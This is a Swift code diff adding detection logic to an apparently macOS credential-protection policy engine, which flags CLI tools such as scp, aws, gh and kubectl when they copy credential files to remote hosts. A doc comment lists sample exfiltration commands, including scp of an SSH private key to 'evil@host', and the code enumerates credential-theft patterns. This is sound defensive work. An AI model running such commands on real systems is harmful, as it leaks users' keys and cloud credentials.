@@ -270,6 +270,26 @@ public final class PolicyEngine: @unchecked Sendable {
             return nil
         }
 
+        // Built-in vault owners (scp, git, aws, gh, kubectl, ...) are trusted to USE their credentials, not to ship the
+        // credential files themselves to a remote destination. User-created trust rules (`.trustedRule`) are not overridden.
+        if decision.verdict == .allowed,
+           decision.threatKind == .ownerAccess,
+           !match.isScriptBodyMatch,
+           let transferReason = Self.ownerToolTransferReason(
+               processName: actor.processName,
+               arguments: actor.arguments,
+               matchedPath: match.matchedPath,
+               rawArgument: match.rawArgument,
+               homeDirectory: homeDirectory
+           ) {
+            let effectiveMode = Self.resolveEffectiveMode(globalMode: globalMode, vaultMode: decision.vault.mode)
+            decision.verdict = Self.unauthorizedVerdict(for: effectiveMode)
+            decision.threatKind = .heuristicDataLeak
+            decision.operation = "exfiltrates"
+            decision.reason = "Active data-leak block: \(actor.displayChain) is an owner of \(decision.vault.name) but \(transferReason)."
+            return decision
+        }
+
         if decision.verdict != .allowed {
             if let exfilSink = ExfiltrationHeuristicEngine.detectActiveNetworkExfiltrationSink(
                 processName: actor.processName,
@@ -287,6 +307,233 @@ public final class PolicyEngine: @unchecked Sendable {
             }
         }
         return decision
+    }
+
+    // MARK: - Owner-Tool Transfer Detection
+
+    /// Returns a human-readable reason when a built-in vault-owner CLI is invoked to transfer an explicitly named vault file
+    /// to a remote destination (e.g. `scp ~/.ssh/id_ed25519 evil@host:`, `aws s3 cp ~/.aws/credentials s3://bucket`,
+    /// `gh gist create ~/.config/gh/hosts.yml`). Pure argv string analysis (no syscalls) so it is safe on the pre-exec hot path.
+    public static func ownerToolTransferReason(
+        processName: String,
+        arguments: [String],
+        matchedPath: String,
+        rawArgument: String? = nil,
+        homeDirectory: String
+    ) -> String? {
+        let tool = processName.lowercased()
+        let transferTools: Set<String> = ["scp", "sftp", "git", "aws", "gh", "kubectl", "gsutil", "gcloud", "az", "docker"]
+        guard transferTools.contains(tool), arguments.count > 1 else { return nil }
+
+        let normHome = normalizePath(homeDirectory, homeDirectory: homeDirectory)
+        let normMatched = normalizePath(matchedPath, homeDirectory: normHome)
+        let tokens = Array(arguments.dropFirst())
+
+        func refersToVault(_ rawToken: String) -> Bool {
+            var token = rawToken
+            if let raw = rawArgument, !raw.isEmpty, token == raw {
+                return true
+            }
+            for scheme in ["fileb://", "file://"] where token.hasPrefix(scheme) {
+                token = String(token.dropFirst(scheme.count))
+            }
+            if token.hasPrefix("@") {
+                token = String(token.dropFirst())
+            }
+            guard !token.isEmpty, !token.hasPrefix("-") else { return false }
+            if token.hasPrefix("$HOME/") {
+                token = normHome + String(token.dropFirst("$HOME".count))
+            } else if token.hasPrefix("${HOME}/") {
+                token = normHome + String(token.dropFirst("${HOME}".count))
+            }
+            if token.hasPrefix("/") || token.hasPrefix("~") {
+                let norm = normalizePath(token, homeDirectory: normHome)
+                return norm == normMatched
+                    || norm.hasPrefix(normMatched + "/")
+                    || normMatched.hasPrefix(norm + "/")
+            }
+            // Relative operand already resolved against the process CWD by CommandPayloadAnalyzer
+            var rel = token
+            while rel.hasPrefix("./") { rel = String(rel.dropFirst(2)) }
+            return !rel.isEmpty && rel != "." && normMatched.hasSuffix("/" + rel)
+        }
+
+        func valueAfterEquals(_ token: String, keys: [String]) -> String? {
+            for key in keys where token.hasPrefix(key + "=") {
+                return String(token.dropFirst(key.count + 1))
+            }
+            return nil
+        }
+
+        func isRemoteSpec(_ token: String) -> Bool {
+            let lower = token.lowercased()
+            let remoteSchemes = ["scp://", "sftp://", "rsync://", "s3://", "gs://", "az://", "https://", "http://", "ssh://"]
+            if remoteSchemes.contains(where: { lower.hasPrefix($0) }) {
+                return true
+            }
+            guard !token.hasPrefix("/"), !token.hasPrefix("."), !token.hasPrefix("~"),
+                  let colon = token.firstIndex(of: ":") else {
+                return false
+            }
+            let hostPart = token[..<colon]
+            return !hostPart.isEmpty && !hostPart.contains("/")
+        }
+
+        /// Splits tokens into positional operands, skipping options and the values of options that take an argument.
+        func operands(skippingValuesOf valueOptions: Set<String>) -> [String] {
+            var result: [String] = []
+            var idx = 0
+            var afterDoubleDash = false
+            while idx < tokens.count {
+                let tok = tokens[idx]
+                if !afterDoubleDash && tok == "--" {
+                    afterDoubleDash = true
+                } else if !afterDoubleDash && tok.hasPrefix("-") && tok.count > 1 {
+                    if valueOptions.contains(tok) { idx += 1 }
+                } else {
+                    result.append(tok)
+                }
+                idx += 1
+            }
+            return result
+        }
+
+        let displayPath = (normMatched as NSString).abbreviatingWithTildeInPath
+
+        switch tool {
+        case "scp":
+            let ops = operands(skippingValuesOf: ["-c", "-D", "-F", "-i", "-J", "-l", "-o", "-P", "-S", "-X"])
+            guard ops.count >= 2, let dest = ops.last, isRemoteSpec(dest),
+                  ops.dropLast().contains(where: refersToVault) else {
+                return nil
+            }
+            return "was invoked to copy \(displayPath) to remote destination '\(dest)'"
+
+        case "sftp":
+            let ops = operands(skippingValuesOf: ["-B", "-b", "-c", "-D", "-F", "-i", "-J", "-l", "-o", "-P", "-R", "-S", "-s", "-X"])
+            let batchFileIsVault: Bool = {
+                guard let bIdx = tokens.firstIndex(of: "-b"), bIdx + 1 < tokens.count else { return false }
+                return refersToVault(tokens[bIdx + 1])
+            }()
+            guard ops.contains(where: refersToVault) || batchFileIsVault else { return nil }
+            return "was invoked with \(displayPath) as a transfer operand"
+
+        case "git":
+            var idx = 0
+            var subcommand: String?
+            var contextDirIsVault = false
+            let globalValueOptions: Set<String> = ["-c", "-C", "--git-dir", "--work-tree", "--namespace", "--exec-path"]
+            while idx < tokens.count {
+                let tok = tokens[idx]
+                if globalValueOptions.contains(tok) {
+                    if (tok == "-C" || tok == "--git-dir" || tok == "--work-tree"), idx + 1 < tokens.count,
+                       refersToVault(tokens[idx + 1]) {
+                        contextDirIsVault = true
+                    }
+                    idx += 2
+                    continue
+                }
+                if let value = valueAfterEquals(tok, keys: ["--git-dir", "--work-tree"]), refersToVault(value) {
+                    contextDirIsVault = true
+                }
+                if tok.hasPrefix("-") {
+                    idx += 1
+                    continue
+                }
+                subcommand = tok.lowercased()
+                break
+            }
+            let riskySubcommands: Set<String> = [
+                "add", "hash-object", "send-email", "commit", "notes", "archive", "bundle", "stash", "mv", "update-index"
+            ]
+            guard let sub = subcommand, riskySubcommands.contains(sub) else { return nil }
+            let afterSub = tokens.drop(while: { $0.lowercased() != sub }).dropFirst()
+            let operandRefersToVault = afterSub.contains { tok in
+                refersToVault(tok) || (valueAfterEquals(tok, keys: ["--file", "-F"]).map(refersToVault) ?? false)
+            }
+            guard operandRefersToVault || contextDirIsVault else { return nil }
+            return "was invoked as 'git \(sub)' on \(displayPath), which stages credential material into a repository"
+
+        case "aws":
+            let lowerTokens = tokens.map { $0.lowercased() }
+            if lowerTokens.contains("s3"),
+               lowerTokens.contains(where: { ["cp", "mv", "sync"].contains($0) }),
+               tokens.contains(where: { $0.lowercased().hasPrefix("s3://") }),
+               tokens.contains(where: { !$0.lowercased().hasPrefix("s3://") && refersToVault($0) }) {
+                return "was invoked to upload \(displayPath) to S3"
+            }
+            if !lowerTokens.contains("configure"),
+               tokens.contains(where: { tok in
+                   let lower = tok.lowercased()
+                   let candidate = lower.hasPrefix("file://") || lower.hasPrefix("fileb://")
+                       ? tok
+                       : (tok.split(separator: "=", maxSplits: 1).count == 2 ? String(tok.split(separator: "=", maxSplits: 1)[1]) : "")
+                   let lc = candidate.lowercased()
+                   return (lc.hasPrefix("file://") || lc.hasPrefix("fileb://")) && refersToVault(candidate)
+               }) {
+                return "was invoked with \(displayPath) as a file:// request payload"
+            }
+            return nil
+
+        case "gh":
+            // gh reads ~/.config/gh/hosts.yml implicitly; naming a vault file explicitly is never needed for normal use.
+            let explicit = tokens.contains { tok in
+                if refersToVault(tok) { return true }
+                if let eq = tok.firstIndex(of: "=") {
+                    return refersToVault(String(tok[tok.index(after: eq)...]))
+                }
+                return false
+            }
+            return explicit ? "was invoked with \(displayPath) as an explicit upload/request argument" : nil
+
+        case "kubectl":
+            let ops = operands(skippingValuesOf: ["-n", "--namespace", "-c", "--container", "--context", "--kubeconfig", "--cluster", "--user"])
+            if ops.first?.lowercased() == "cp", ops.count >= 3, let dest = ops.last, dest.contains(":"),
+               ops.dropFirst().dropLast().contains(where: refersToVault) {
+                return "was invoked to copy \(displayPath) into a remote pod (\(dest))"
+            }
+            if tokens.contains(where: { tok in
+                guard let value = valueAfterEquals(tok, keys: ["--from-file", "--from-env-file"]) else { return false }
+                let path = value.split(separator: "=", maxSplits: 1).last.map(String.init) ?? value
+                return refersToVault(path)
+            }) {
+                return "was invoked to embed \(displayPath) into a cluster Secret/ConfigMap"
+            }
+            return nil
+
+        case "gsutil", "gcloud":
+            let lowerTokens = tokens.map { $0.lowercased() }
+            let isStorageCopy = lowerTokens.contains(where: { ["cp", "mv", "rsync"].contains($0) })
+                && (tool == "gsutil" || lowerTokens.contains("storage"))
+            if isStorageCopy,
+               tokens.contains(where: { $0.lowercased().hasPrefix("gs://") }),
+               tokens.contains(where: { !$0.lowercased().hasPrefix("gs://") && refersToVault($0) }) {
+                return "was invoked to upload \(displayPath) to Google Cloud Storage"
+            }
+            if tokens.contains(where: { valueAfterEquals($0, keys: ["--data-file"]).map(refersToVault) ?? false }) {
+                return "was invoked to store \(displayPath) as a remote secret payload"
+            }
+            return nil
+
+        case "az":
+            let lowerTokens = tokens.map { $0.lowercased() }
+            guard lowerTokens.contains(where: { $0.hasPrefix("upload") }) else { return nil }
+            let explicit = tokens.contains { tok in
+                refersToVault(tok) || (valueAfterEquals(tok, keys: ["--file", "--source"]).map(refersToVault) ?? false)
+            }
+            return explicit ? "was invoked to upload \(displayPath) to Azure Storage" : nil
+
+        case "docker":
+            let ops = operands(skippingValuesOf: ["-H", "--host", "--context", "--config", "-c"])
+            guard ops.first?.lowercased() == "cp", ops.count >= 3, let dest = ops.last, dest.contains(":"),
+                  ops.dropFirst().dropLast().contains(where: refersToVault) else {
+                return nil
+            }
+            return "was invoked to copy \(displayPath) into container '\(dest)'"
+
+        default:
+            return nil
+        }
     }
 
     /// Detects command-line credential harvesting techniques common to macOS infostealers
